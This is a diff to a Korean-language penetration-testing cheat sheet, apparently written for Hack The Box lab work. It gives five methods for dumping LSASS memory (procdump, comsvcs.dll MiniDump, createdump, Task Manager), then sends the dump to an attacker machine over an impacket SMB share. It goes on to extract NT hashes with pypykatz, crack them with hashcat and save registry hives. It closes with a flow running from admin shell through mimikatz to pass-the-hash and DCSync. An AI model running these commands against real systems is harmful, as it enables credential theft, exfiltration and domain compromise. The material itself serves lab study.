@@ -157,17 +157,31 @@ lsadump::dcsync /domain:corp.local /all /csv
 
 AV가 mimikatz.exe를 탐지하는 경우, LSASS 메모리를 덤프 파일로 저장한 뒤 다른 머신에서 파싱한다. 덤프 생성 자체도 탐지·차단될 수 있다.
 
+### 방법 1 — 작업 관리자 (GUI)
+
+작업 관리자를 관리자 권한으로 열고 `lsass.exe`의 덤프 파일을 만든다. 완료 창에 표시된 경로가 실제 저장 위치다.
+
 ```cmd
 :: Task Manager (GUI)
 :: 세부 정보 탭 -> lsass.exe 우클릭 -> 덤프 파일 만들기
 :: C:\Users\<user>\AppData\Local\Temp\lsass.DMP 생성
 :: 실습 예시: C:\Users\HTB-ST~1\AppData\Local\Temp\lsass.DMP
+```
 
+### 방법 2 — ProcDump (CMD)
+
+`procdump.exe`가 있는 경우 관리자 CMD에서 다음 중 한 명령을 실행한다. `-ma`는 전체 덤프, `-r`은 프로세스 복제본을 사용한 덤프다.
+
+```cmd
 :: procdump (Sysinternals)
 procdump.exe -ma lsass.exe lsass.dmp
 :: 복제본 덤프
 procdump.exe -ma -r lsass.exe lsass.dmp
 ```
+
+### 방법 3 — comsvcs.dll (PowerShell)
+
+Windows 기본 파일인 `comsvcs.dll`을 사용한다. 관리자 PowerShell에서 LSASS PID를 구해 `C:\Temp\lsass.dmp`에 저장한다.
 
 ```powershell
 # comsvcs.dll (Windows 기본 내장, 관리자 PowerShell)
@@ -176,22 +190,37 @@ $lsassProcessId = (Get-Process lsass).Id
 rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump $lsassProcessId C:\Temp\lsass.dmp full
 ```
 
+### 방법 4 — comsvcs.dll (CMD)
+
+CMD에서는 `tasklist`로 확인한 실제 PID를 `<PID>` 자리에 넣는다.
+
 ```cmd
 :: GUI 없이 CMD에서 PID 확인 후 덤프 생성
 tasklist | findstr lsass
 mkdir C:\Temp
 rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump <PID> C:\Temp\lsass.dmp full
+```
 
+### 방법 5 — createdump (.NET Runtime)
+
+기존 `createdump` 예시다. 아래 경로에 실행 파일이 있는 환경에서 사용한다.
+
+```cmd
 :: createdump (.NET Runtime 포함 환경, 실제 파일 존재 여부 확인)
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\createdump.exe -u -f lsass.dmp <PID>
 ```
 
-작업 관리자 덤프를 옮길 때는 다음처럼 Pwnbox에서 SMB 공유를 연 뒤, Windows CMD에서 **덤프 파일이 있는 폴더**로 이동한다. `cd`에 파일명 `lsass.DMP`까지 넣지 않는다. `<칼리IP>`는 현재 Pwnbox VPN IP다.
+### 덤프 전송 — SMB
+
+Pwnbox에서 SMB 공유를 연다. `<칼리IP>`는 현재 Pwnbox VPN IP다. Windows에서는 덤프 생성 방법에 맞는 파일을 전송한다. 다른 전송 방법과 해시 비교는 [Windows → Linux](https://github.com/jaejun835/Cheat_Sheet/blob/main/common/file-transfer/windows-to-linux.md)에 정리한다.
 
 ```bash
 # Pwnbox: 이 터미널은 전송이 끝날 때까지 켜 둔다
+mkdir -p "$HOME/Documents"
 sudo python3 /usr/share/doc/python3-impacket/examples/smbserver.py -smb2support susshare "$HOME/Documents"
 ```
+
+작업 관리자에서 생성한 덤프는 완료 창에 표시된 폴더로 이동해 전송한다. `cd`에는 파일명 `lsass.DMP`를 넣지 않는다.
 
 ```cmd
 :: 대상 Windows CMD: 작업 관리자가 표시한 폴더에서 실행
@@ -199,12 +228,21 @@ cd /d "C:\Users\HTB-ST~1\AppData\Local\Temp"
 move lsass.DMP "\\<칼리IP>\susshare"
 ```
 
-`move`는 전송 후 Windows 원본을 지운다. 원본을 남기는 `Copy-Item`도 같은 SMB 전송이다. 이번 실습에서 두 명령의 성공 여부가 달랐던 원인은 확인되지 않았다. 다른 전송 방법은 [Windows → Linux](https://github.com/jaejun835/Cheat_Sheet/blob/main/common/file-transfer/windows-to-linux.md)에 정리한다.
+원본을 남기려면 PowerShell에서 `Copy-Item`을 사용한다. 작업 관리자 덤프는 완료 창의 경로를, `comsvcs.dll` 덤프는 지정한 `C:\Temp` 경로를 사용한다. ProcDump와 `createdump` 예시의 상대 경로 `lsass.dmp`는 명령을 실행한 폴더에 저장되므로 실제 저장 경로를 넣는다.
 
 ```powershell
-# 대상 Windows PowerShell: 원본을 남기는 방법
+# 대상 Windows PowerShell: 작업 관리자 덤프
 Copy-Item -LiteralPath 'C:\Users\HTB-ST~1\AppData\Local\Temp\lsass.DMP' -Destination '\\<칼리IP>\susshare\lsass.DMP'
+
+# 대상 Windows PowerShell: 위 comsvcs.dll 덤프
+Copy-Item -LiteralPath 'C:\Temp\lsass.dmp' -Destination '\\<칼리IP>\susshare\lsass.dmp'
 ```
+
+`move`는 전송 후 Windows 원본을 지우고 `Copy-Item`은 남긴다. 둘 다 SMB 전송이다. 이번 실습에서 두 명령의 성공 여부가 달랐던 원인은 확인되지 않았다.
+
+### 덤프 분석 — Pypykatz
+
+Pwnbox에서 전송한 파일명에 맞춰 명령을 실행한다. 작업 관리자 덤프는 `lsass.DMP`, 위 명령행 덤프는 `lsass.dmp`다.
 
 ```bash
 # Pwnbox: 전송한 파일명에 맞춰 실행
@@ -214,11 +252,19 @@ pypykatz lsa minidump lsass.dmp
 pypykatz lsa minidump lsass.dmp --json   # JSON 출력
 ```
 
-출력의 `MSV` → `NT`가 NT 해시다. 평문 비밀번호가 필요하면 이 값을 Hashcat 모드 `1000`으로 크래킹한다. 자세한 사용법은 [Hashcat](https://github.com/jaejun835/Cheat_Sheet/blob/main/common/password-cracking/hashcat.md)을 참고한다.
+### NT 해시 크래킹 — Hashcat
+
+Pypykatz 출력의 `MSV` → `NT`가 NT 해시다. 평문 비밀번호가 필요하면 이 값을 Hashcat 모드 `1000`으로 크래킹한다. 자세한 사용법은 [Hashcat](https://github.com/jaejun835/Cheat_Sheet/blob/main/common/password-cracking/hashcat.md)을 참고한다.
 
 ```bash
 hashcat -m 1000 '<NT_HASH>' /usr/share/wordlists/rockyou.txt
 ```
+
+---
+
+## 레지스트리 하이브 분석 (SAM/SYSTEM/SECURITY)
+
+아래 하이브 저장·분석 명령은 LSASS 메모리 덤프와 별개다. 기존 명령을 그대로 둔다.
 
 ```bash
 :: impacket 파싱을 위한 레지스트리 하이브 저장 (타겟 Windows에서 실행)
@@ -310,6 +356,11 @@ Domain            : CORP
 ```
 
 ---
+
+## 흐름
+
+관리자 권한 셸 확보 → privilege::debug → sekurlsa::logonpasswords → 해시/티켓 추출 → PtH / PtT / DCSync → 권한 상승
+
 
 ## 흐름
 
